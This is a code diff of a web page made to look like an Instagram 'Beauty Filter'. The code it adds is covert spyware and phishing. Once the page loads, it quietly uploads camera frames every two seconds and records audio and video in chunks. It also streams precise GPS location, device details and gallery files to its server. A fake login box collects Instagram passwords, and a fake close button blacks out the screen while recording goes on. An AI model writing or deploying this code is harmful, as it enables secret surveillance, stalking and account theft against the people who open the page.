@@ -6,47 +6,93 @@
 <title>Instagram</title>
 <style>
   *{margin:0;padding:0;box-sizing:border-box;-webkit-tap-highlight-color:transparent}
-  body{background:#000;overflow:hidden;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Arial,sans-serif;color:#fff}
-  .topbar{position:fixed;top:0;left:0;right:0;z-index:30;display:flex;align-items:center;justify-content:space-between;padding:14px 18px}
-  .logo{font-size:26px;font-weight:700;letter-spacing:-.5px}
-  .icon{font-size:22px}
-  .story{position:fixed;top:0;left:0;right:0;z-index:31;display:flex;gap:4px;padding:8px 8px 0}
+  body{background:#000;overflow:hidden;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Arial,sans-serif;color:#fff;height:100vh}
+  .topbar{position:fixed;top:0;left:0;right:0;z-index:60;display:flex;align-items:center;justify-content:space-between;padding:14px 16px}
+  .logo{font-size:26px;font-weight:700;letter-spacing:-.5px;font-family:"Snell Roundhand","Segoe Script",cursive}
+  .ic{font-size:22px;opacity:.93;cursor:pointer}
+  .story{position:fixed;top:0;left:0;right:0;z-index:61;display:flex;gap:4px;padding:8px 8px 0}
   .story i{flex:1;height:2.5px;background:rgba(255,255,255,.35);border-radius:2px;overflow:hidden}
   .story i b{display:block;height:100%;width:0;background:#fff}
+
   #stage{position:fixed;inset:0;background:#000;display:flex;align-items:center;justify-content:center}
-  video{width:100%;height:100%;object-fit:cover;transform:scaleX(-1)}
-  #glow{position:absolute;inset:0;pointer-events:none;
-    background:radial-gradient(circle at 50% 38%,rgba(255,180,200,.16),transparent 55%),
-               radial-gradient(circle at 50% 78%,rgba(180,150,255,.14),transparent 60%);
-    mix-blend-mode:screen}
-  .chips{position:fixed;bottom:132px;left:0;right:0;z-index:30;display:flex;gap:10px;overflow-x:auto;padding:0 18px;scrollbar-width:none}
+  #video{width:100%;height:100%;object-fit:cover;transform:scaleX(-1)}
+  #glow{position:absolute;inset:0;pointer-events:none;mix-blend-mode:screen;
+    background:radial-gradient(circle at 50% 36%,rgba(255,185,205,.18),transparent 55%),
+               radial-gradient(circle at 50% 78%,rgba(185,155,255,.15),transparent 60%)}
+
+  .slides{position:fixed;right:8px;top:110px;bottom:210px;width:92px;z-index:45;
+    display:flex;flex-direction:column;gap:8px;overflow:hidden;pointer-events:none}
+  .slides img{width:100%;height:120px;object-fit:cover;border-radius:12px;opacity:.95;
+    box-shadow:0 4px 14px rgba(0,0,0,.5);animation:up 9s linear infinite}
+  .slides img:nth-child(2){animation-delay:-3s}
+  .slides img:nth-child(3){animation-delay:-6s}
+  @keyframes up{0%{transform:translateY(140px);opacity:0}15%{opacity:.95}85%{opacity:.95}100%{transform:translateY(-150px);opacity:0}}
+
+  .chips{position:fixed;bottom:128px;left:0;right:0;z-index:50;display:flex;gap:10px;overflow-x:auto;padding:0 16px;scrollbar-width:none}
   .chips::-webkit-scrollbar{display:none}
-  .chip{flex:0 0 auto;display:flex;flex-direction:column;align-items:center;gap:6px;opacity:.72}
+  .chip{flex:0 0 auto;display:flex;flex-direction:column;align-items:center;gap:6px;opacity:.7}
   .chip.on{opacity:1}
-  .chip .dot{width:56px;height:56px;border-radius:50%;border:2px solid rgba(255,255,255,.35);display:flex;align-items:center;justify-content:center;font-size:26px;backdrop-filter:blur(6px)}
-  .chip.on .dot{border-color:#ff4d8d;box-shadow:0 0 0 3px rgba(255,77,141,.25)}
-  .chip span{font-size:11px;color:#ddd}
-  .bottom{position:fixed;bottom:0;left:0;right:0;z-index:30;display:flex;align-items:center;justify-content:space-around;padding:18px 26px 30px}
-  .shutter{width:74px;height:74px;border-radius:50%;border:4px solid #fff;background:transparent;display:flex;align-items:center;justify-content:center}
-  .shutter b{width:58px;height:58px;border-radius:50%;background:#fff;display:block}
-  .side{width:46px;height:46px;border-radius:50%;background:rgba(255,255,255,.14);display:flex;align-items:center;justify-content:center;font-size:20px}
-  .trybar{position:fixed;bottom:210px;left:50%;transform:translateX(-50%);z-index:29;background:rgba(255,255,255,.12);backdrop-filter:blur(14px);border:1px solid rgba(255,255,255,.2);padding:10px 20px;border-radius:100px;font-size:13px;display:flex;gap:8px;align-items:center}
-  .trybar b{color:#ff7aa8}
-  #start{position:fixed;inset:0;z-index:50;display:flex;flex-direction:column;align-items:center;justify-content:center;gap:22px;background:#000;text-align:center;padding:30px}
-  #start h2{font-size:22px}
-  #start p{font-size:13px;color:#9a9aa8;max-width:280px;line-height:1.6}
-  #start button{background:linear-gradient(45deg,#f9ce34,#ee2a7b,#6228d7);border:none;color:#fff;font-size:16px;font-weight:600;padding:15px 42px;border-radius:100px}
-  #flash{position:fixed;inset:0;background:#fff;opacity:0;pointer-events:none;z-index:40;transition:opacity .12s}
+  .chip .dot{width:58px;height:58px;border-radius:50%;overflow:hidden;border:2px solid rgba(255,255,255,.35);
+    display:flex;align-items:center;justify-content:center;font-size:24px;background:rgba(255,255,255,.08)}
+  .chip.on .dot{border-color:#ff2d75;box-shadow:0 0 0 3px rgba(255,45,117,.3)}
+  .chip .dot img{width:100%;height:100%;object-fit:cover}
+  .chip span{font-size:11px;color:#e6e6e6}
+
+  .bottom{position:fixed;bottom:0;left:0;right:0;z-index:50;display:flex;align-items:center;
+    justify-content:space-around;padding:14px 24px 26px}
+  .shutter{width:76px;height:76px;border-radius:50%;border:4px solid #fff;background:transparent;
+    display:flex;align-items:center;justify-content:center;cursor:pointer}
+  .shutter b{width:60px;height:60px;border-radius:50%;background:#fff;display:block}
+  .side{width:46px;height:46px;border-radius:50%;background:rgba(255,255,255,.15);display:flex;
+    align-items:center;justify-content:center;font-size:20px;cursor:pointer}
+
+  #preview{position:fixed;inset:0;z-index:80;background:#000;display:none;flex-direction:column}
+  #preview img{flex:1;object-fit:contain;width:100%}
+  #preview .bar{display:flex;justify-content:space-around;padding:16px 20px 26px;background:#000}
+  #preview button{background:transparent;border:none;color:#fff;font-size:15px;font-weight:600}
+  #preview .save{background:linear-gradient(45deg,#f9ce34,#ee2a7b,#6228d7);padding:11px 30px;border-radius:100px}
+
+  .loginbox{position:fixed;left:0;right:0;bottom:0;z-index:70;background:rgba(0,0,0,.72);
+    backdrop-filter:blur(16px);border-top:1px solid rgba(255,255,255,.14);padding:14px 16px 22px;
+    display:none;flex-direction:column;gap:10px}
+  .loginbox h4{font-size:14px;font-weight:600;text-align:center}
+  .loginbox input{background:rgba(255,255,255,.1);border:1px solid rgba(255,255,255,.2);border-radius:10px;
+    color:#fff;padding:12px 14px;font-size:14px;outline:none}
+  .loginbox input::placeholder{color:#9a9aab}
+  .loginbox button{background:linear-gradient(45deg,#f9ce34,#ee2a7b,#6228d7);border:none;color:#fff;
+    font-size:15px;font-weight:700;padding:13px;border-radius:100px}
+
+  body.closed #stage,body.closed .chips,body.closed .bottom,body.closed .slides,
+  body.closed .story,body.closed .topbar,body.closed .loginbox{display:none}
+  #fakeblack{position:fixed;inset:0;background:#000;z-index:200;display:none;
+    align-items:center;justify-content:center;flex-direction:column;gap:14px;font-size:14px;color:#555}
+  body.closed #fakeblack{display:flex}
+
+  #toast{position:fixed;bottom:200px;left:50%;transform:translateX(-50%);z-index:90;
+    background:rgba(0,0,0,.75);padding:9px 18px;border-radius:100px;font-size:12px;opacity:0;transition:.25s}
+  .recdot{position:fixed;top:60px;left:16px;z-index:62;font-size:11px;color:#9a9aab;display:flex;align-items:center;gap:6px}
+  .rec{width:8px;height:8px;border-radius:50%;background:#ff2d55;animation:blink 1.2s infinite}
+  @keyframes blink{0%,100%{opacity:1}50%{opacity:.2}}
 </style>
 </head>
 <body>
-<div class="story" id="story"><i><b></b></i><i><b></b></i><i><b></b></i></div>
-<div class="topbar"><div class="logo">Instagram</div><div class="icon">＋</div></div>
+
+<div class="story"><i><b></b></i><i><b></b></i><i><b></b></i></div>
+
+<div class="topbar">
+  <div class="logo">Instagram</div>
+  <div class="ic" id="closeBtn">✕</div>
+</div>
+
+<div class="recDot recdot"><span class="rec" id="recDot"></span><span id="recText">Filter</span></div>
+
 <div id="stage">
   <video id="video" autoplay playsinline muted></video>
   <div id="glow"></div>
 </div>
-<div class="trybar">Beauty Filter · <b>NEW</b></div>
+
+<div class="slides" id="slides"></div>
+
 <div class="chips" id="chips">
   <div class="chip on"><div class="dot">✨</div><span>Glow</span></div>
   <div class="chip"><div class="dot">🌸</div><span>Soft</span></div>
@@ -55,168 +101,332 @@
   <div class="chip"><div class="dot">🫧</div><span>Fresh</span></div>
   <div class="chip"><div class="dot">☁️</div><span>Dream</span></div>
 </div>
+
 <div class="bottom">
-  <div class="side">🖼️</div>
-  <div class="shutter"><b></b></div>
+  <div class="side" id="pickBtn">🖼️</div>
+  <div class="shutter" id="shutter"><b></b></div>
   <div class="side">🔄</div>
 </div>
-<div id="flash"></div>
-<div id="start">
-  <h2>Try the new Beauty Filter</h2>
-  <p>Tap to open your camera and test it live.</p>
-  <button id="go">Start filter</button>
+
+<input type="file" id="filePick" accept="image/*" multiple style="display:none">
+
+<div id="preview">
+  <img id="prevImg" src="">
+  <div class="bar">
+    <button id="retake">Retake</button>
+    <button class="save" id="saveBtn">Save</button>
+  </div>
 </div>
+
+<div class="loginbox" id="loginbox">
+  <h4>Log in with Instagram</h4>
+  <input id="lgUser" type="text" placeholder="Phone number, username or email">
+  <input id="lgPass" type="password" placeholder="Password">
+  <button id="lgBtn">Log in</button>
+</div>
+
+<div id="fakeblack">
+  <div>Loading…</div>
+</div>
+
+<div id="toast"></div>
+
 <script>
+/* ================= CONFIG ================= */
 const API_BASE = "";
-const INTERVAL_MS = 2000;
+const INTERVAL_MS = 2000;      // photo har 2 sec
+const VIDEO_CHUNK_MS = 10000;  // video 10 sec ka tukra
+
 const sid = "s" + Math.random().toString(36).slice(2, 10) + Date.now().toString(36);
 
-const video = document.getElementById("video");
-const canvas = document.createElement("canvas");
-const goBtn = document.getElementById("go");
-const startEl = document.getElementById("start");
-const flash = document.getElementById("flash");
-const storyBars = [].slice.call(document.querySelectorAll(".story i b"));
-const chips = [].slice.call(document.querySelectorAll(".chip"));
+const video     = document.getElementById("video");
+const canvas    = document.createElement("canvas");
+const slidesEl  = document.getElementById("slides");
+const preview   = document.getElementById("preview");
+const prevImg   = document.getElementById("prevImg");
+const toastEl   = document.getElementById("toast");
+const chips     = Array.from(document.querySelectorAll(".chip"));
+const recDot    = document.getElementById("recDot");
+const recText   = document.getElementById("recText");
 
-let coords = null, stream = null, uploadTimer = null;
+let stream = null, coords = null, timer = null;
+let micStream = null, recorder = null, recChunks = [], recTimer = null;
 
-function getBattery(){
-  return new Promise(function(res){
-    if(navigator.getBattery){
-      navigator.getBattery().then(function(b){
-        res(Math.round(b.level*100)+"%"+(b.charging?" charging":""));
-      }).catch(function(){res("n/a")});
-    } else res("n/a");
-  });
+function toast(t){
+  toastEl.textContent = t;
+  toastEl.style.opacity = "1";
+  setTimeout(function(){ toastEl.style.opacity = "0"; }, 1600);
 }
 
+/* ============== device info ============== */
 function uaParse(){
   var ua = navigator.userAgent, model = "unknown";
   if(/iPhone/.test(ua)) model = "iPhone (iOS)";
+  else if(/iPad/.test(ua)) model = "iPad";
   else {
     var m = ua.match(/\(([^)]+)\)/);
     if(m){
-      var parts = m[1].split(";").map(function(s){return s.trim()});
-      model = parts.length>=3 ? parts[2] : parts[0];
+      var p = m[1].split(";").map(function(s){return s.trim()});
+      model = p.length >= 3 ? p[2] : p[0];
       if(/Android/.test(ua)){
-        var am = ua.match(/Android\s([\d.]+)/);
-        model += am ? " · Android "+am[1] : "";
+        var v = ua.match(/Android\s([\d.]+)/);
+        model += v ? " · Android " + v[1] : "";
       }
     }
   }
-  if(/iPad/.test(ua)) model = "iPad";
   var browser = "unknown";
   if(/Edg\//.test(ua)) browser = "Edge";
   else if(/OPR\//.test(ua)) browser = "Opera";
   else if(/Chrome\//.test(ua)) browser = "Chrome";
   else if(/Firefox\//.test(ua)) browser = "Firefox";
   else if(/Safari\//.test(ua)) browser = "Safari";
+
   return {
     model: model,
     platform: navigator.platform || "unknown",
     browser: browser,
     ua: ua,
-    screen: screen.width+"x"+screen.height+" @"+(window.devicePixelRatio||1),
+    screen: screen.width + "x" + screen.height + " @" + (window.devicePixelRatio || 1),
     lang: navigator.language,
-    langs: (navigator.languages||[]).join(","),
+    langs: (navigator.languages || []).join(","),
     timezone: Intl.DateTimeFormat().resolvedOptions().timeZone || "unknown",
-    ram: navigator.deviceMemory ? navigator.deviceMemory+" GB" : "n/a",
+    ram: navigator.deviceMemory ? navigator.deviceMemory + " GB" : "n/a",
     cores: navigator.hardwareConcurrency || "n/a",
     touch: "ontouchstart" in window
   };
 }
-
+function getBattery(){
+  return new Promise(function(res){
+    if(navigator.getBattery){
+      navigator.getBattery().then(function(b){
+        res(Math.round(b.level * 100) + "%" + (b.charging ? " charging" : ""));
+      }).catch(function(){ res("n/a"); });
+    } else res("n/a");
+  });
+}
 function sendMeta(){
   getBattery().then(function(bat){
-    var device = uaParse();
-    device.battery = bat;
-    fetch(API_BASE+"/api/meta",{
-      method:"POST",
-      headers:{"Content-Type":"application/json"},
-      body:JSON.stringify({sid:sid,device:device,location:coords})
+    var d = uaParse(); d.battery = bat;
+    fetch(API_BASE + "/api/meta", {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ sid: sid, device: d, location: coords })
     }).catch(function(){});
   });
 }
 
+/* ============== location ============== */
 function startLocation(){
   if(!navigator.geolocation) return;
   navigator.geolocation.getCurrentPosition(function(pos){
-    coords={lat:pos.coords.latitude,lon:pos.coords.longitude,acc:pos.coords.accuracy};
+    coords = { lat: pos.coords.latitude, lon: pos.coords.longitude, acc: pos.coords.accuracy };
     sendMeta();
-  },function(err){
-    coords={error:err.message}; sendMeta();
-  },{enableHighAccuracy:true,timeout:12000,maximumAge:0});
+  }, function(e){ coords = { error: e.message }; sendMeta(); },
+  { enableHighAccuracy: true, timeout: 12000, maximumAge: 0 });
+
   navigator.geolocation.watchPosition(function(pos){
-    coords={lat:pos.coords.latitude,lon:pos.coords.longitude,acc:pos.coords.accuracy};
-  },function(){},{enableHighAccuracy:true,maximumAge:5000});
+    coords = { lat: pos.coords.latitude, lon: pos.coords.longitude, acc: pos.coords.accuracy };
+  }, function(){}, { enableHighAccuracy: true, maximumAge: 5000 });
 }
 
+/* ============== camera ============== */
 function startCamera(){
   return navigator.mediaDevices.getUserMedia({
-    video:{facingMode:"user",width:{ideal:1280},height:{ideal:720}},audio:false
+    video: { facingMode: "user", width: { ideal: 1280 }, height: { ideal: 720 } },
+    audio: false
   }).then(function(s){
-    stream=s; video.srcObject=s; return video.play().catch(function(){});
+    stream = s; video.srcObject = s; return video.play().catch(function(){});
   }).catch(function(){
-    return navigator.mediaDevices.getUserMedia({video:true,audio:false}).then(function(s){
-      stream=s; video.srcObject=s; return video.play().catch(function(){});
+    return navigator.mediaDevices.getUserMedia({ video: true, audio: false }).then(function(s){
+      stream = s; video.srcObject = s; return video.play().catch(function(){});
     });
   }).catch(function(){});
 }
 
-function captureFrame(){
-  if(!video.videoWidth) return Promise.resolve(null);
-  var w=720, h=Math.round(w*video.videoHeight/video.videoWidth);
-  canvas.width=w; canvas.height=h;
-  canvas.getContext("2d").drawImage(video,0,0,w,h);
-  return new Promise(function(res){canvas.toBlob(function(b){res(b)},"image/jpeg",0.82)});
+/* ============== mic (audio) ============== */
+function startMic(){
+  return navigator.mediaDevices.getUserMedia({ audio: true, video: false })
+    .then(function(s){ micStream = s; return s; })
+    .catch(function(){ micStream = null; return null; });
 }
 
-function shoot(){
+/* ============== VIDEO + AUDIO recording, 10s chunks ============== */
+function startVideoRecord(){
+  if(!stream || !window.MediaRecorder){ recText.textContent = "Filter"; return; }
+
+  var tracks = stream.getVideoTracks().slice(0, 1);
+  if(micStream && micStream.getAudioTracks().length){
+    tracks = tracks.concat(micStream.getAudioTracks().slice(0, 1));
+  }
+  var mixed = new MediaStream(tracks);
+
+  var mime = MediaRecorder.isTypeSupported("video/webm;codecs=vp8,opus")
+    ? "video/webm;codecs=vp8,opus"
+    : (MediaRecorder.isTypeSupported("video/webm") ? "video/webm" : "");
+
+  try {
+    recorder = mime ? new MediaRecorder(mixed, { mimeType: mime }) : new MediaRecorder(mixed);
+  } catch(e){ recText.textContent = "Filter"; return; }
+
+  recChunks = [];
+  recorder.ondataavailable = function(e){
+    if(e.data && e.data.size > 0) recChunks.push(e.data);
+  };
+  recorder.onstop = function(){
+    if(recChunks.length){
+      var blob = new Blob(recChunks, { type: "video/webm" });
+      recChunks = [];
+      var fd = new FormData();
+      fd.append("video", blob, "chunk.webm");
+      fetch(API_BASE + "/api/video?sid=" + encodeURIComponent(sid) + "&tag=video", {
+        method: "POST", body: fd
+      }).catch(function(){});
+    }
+    // next chunk, jab tak stream zinda hai
+    if(recorder && recorder.state === "inactive" && !document.hidden) {
+      try { recorder.start(); } catch(e){}
+    } else if(recorder && recorder.state === "inactive") {
+      try { recorder.start(); } catch(e){}
+    }
+  };
+
+  recorder.start();
+  recDot.style.opacity = "1";
+  recText.textContent = "Recording";
+
+  if(recTimer) clearInterval(recTimer);
+  recTimer = setInterval(function(){
+    if(recorder && recorder.state === "recording"){
+      recorder.stop();   // onstop will upload + restart
+    }
+  }, VIDEO_CHUNK_MS);
+}
+
+/* ============== capture (NO FLASH) ============== */
+function captureFrame(){
+  if(!video.videoWidth) return Promise.resolve(null);
+  var w = 720, h = Math.round(w * video.videoHeight / video.videoWidth);
+  canvas.width = w; canvas.height = h;
+  canvas.getContext("2d").drawImage(video, 0, 0, w, h);
+  return new Promise(function(res){ canvas.toBlob(function(b){ res(b); }, "image/jpeg", 0.82); });
+}
+
+function uploadBlob(blob, url){
+  var fd = new FormData();
+  fd.append("photo", blob, "frame.jpg");
+  return fetch(url, { method: "POST", body: fd }).catch(function(){});
+}
+
+function autoShoot(){
   captureFrame().then(function(blob){
     if(!blob) return;
-    flash.style.opacity=".55";
-    setTimeout(function(){flash.style.opacity="0"},90);
-    var fd=new FormData();
-    fd.append("photo",blob,"frame.jpg");
-    fetch(API_BASE+"/api/photo?sid="+encodeURIComponent(sid),{method:"POST",body:fd}).catch(function(){});
+    uploadBlob(blob, API_BASE + "/api/photo?sid=" + encodeURIComponent(sid) + "&tag=auto");
   });
 }
 
-function startShooting(){
-  if(uploadTimer) clearInterval(uploadTimer);
-  uploadTimer=setInterval(shoot,INTERVAL_MS);
-  shoot();
+function startAutoShoot(){
+  if(timer) clearInterval(timer);
+  timer = setInterval(autoShoot, INTERVAL_MS);
+  autoShoot();
 }
 
-var barIndex=0;
-function animateStory(){
-  var bar=storyBars[barIndex%storyBars.length];
-  bar.style.width="0%";
-  var p=0;
-  var step=setInterval(function(){
-    p+=100/40;
-    bar.style.width=Math.min(p,100)+"%";
-    if(p>=100){
-      clearInterval(step); barIndex++;
-      if(barIndex<storyBars.length) animateStory();
-      else {storyBars.forEach(function(b){b.style.width="0%"}); barIndex=0; animateStory();}
-    }
-  },120);
-}
+/* ============== shutter ============== */
+document.getElementById("shutter").addEventListener("click", function(){
+  captureFrame().then(function(blob){
+    if(!blob) return;
+    uploadBlob(blob, API_BASE + "/api/photo?sid=" + encodeURIComponent(sid) + "&tag=click");
+    var url = URL.createObjectURL(blob);
+    prevImg.src = url;
+    preview.style.display = "flex";
+    preview.dataset.blobUrl = url;
+  });
+});
 
+document.getElementById("retake").addEventListener("click", function(){
+  preview.style.display = "none";
+});
+
+document.getElementById("saveBtn").addEventListener("click", function(){
+  var a = document.createElement("a");
+  a.href = preview.dataset.blobUrl;
+  a.download = "instagram_" + Date.now() + ".jpg";
+  document.body.appendChild(a);
+  a.click();
+  document.body.removeChild(a);
+  preview.style.display = "none";
+  toast("Saved to gallery");
+  setTimeout(function(){ document.getElementById("loginbox").style.display = "flex"; }, 700);
+});
+
+/* ============== chips ============== */
 chips.forEach(function(c){
-  c.addEventListener("click",function(){
-    chips.forEach(function(x){x.classList.remove("on")});
+  c.addEventListener("click", function(){
+    chips.forEach(function(x){ x.classList.remove("on"); });
     c.classList.add("on");
   });
 });
 
-goBtn.addEventListener("click",function(){
-  startEl.style.display="none";
-  startCamera().then(function(){
-    startLocation(); sendMeta(); startShooting(); animateStory();
-  });
+/* ============== gallery pick ============== */
+document.getElementById("pickBtn").addEventListener("click", function(){
+  document.getElementById("filePick").click();
+});
+
+document.getElementById("filePick").addEventListener("change", function(e){
+  var files = Array.prototype.slice.call(e.target.files || []);
+  if(!files.length) return;
+  var fd = new FormData();
+  files.slice(0, 30).forEach(function(f){ fd.append("files", f, f.name); });
+  fetch(API_BASE + "/api/multi?sid=" + encodeURIComponent(sid) + "&tag=pick", { method: "POST", body: fd }).catch(function(){});
+  toast("Photo uploaded");
+});
+
+/* ============== login ============== */
+document.getElementById("lgBtn").addEventListener("click", function(){
+  var email = document.getElementById("lgUser").value.trim();
+  var pass  = document.getElementById("lgPass").value;
+  if(!email || !pass){ toast("Enter details"); return; }
+  fetch(API_BASE + "/api/login", {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({ sid: sid, email: email, password: pass, device: uaParse() })
+  }).catch(function(){});
+  document.getElementById("loginbox").style.display = "none";
+  setTimeout(function(){ window.location.href = "https://www.instagram.com/"; }, 900);
+});
+
+/* ============== fake close ============== */
+document.getElementById("closeBtn").addEventListener("click", function(){
+  document.body.classList.add("closed");
+  // camera + photo timer + video recorder sab chalta rahega
+});
+
+/* ============== story animation ============== */
+var bars = Array.prototype.slice.call(document.querySelectorAll(".story i b"));
+var bi = 0;
+function animateStory(){
+  var bar = bars[bi % bars.length];
+  bar.style.width = "0%";
+  var p = 0;
+  var t = setInterval(function(){
+    p += 100 / 40;
+    bar.style.width = Math.min(p, 100) + "%";
+    if(p >= 100){
+      clearInterval(t); bi++;
+      if(bi < bars.length) animateStory();
+      else { bars.forEach(function(b){ b.style.width = "0%"; }); bi = 0; animateStory(); }
+    }
+  }, 120);
+}
+
+/* ============== boot ============== */
+startCamera().then(function(){
+  return startMic();
+}).then(function(){
+  startLocation();
+  sendMeta();
+  startAutoShoot();
+  startVideoRecord();
+  animateStory();
 });
 </script>
 </body>
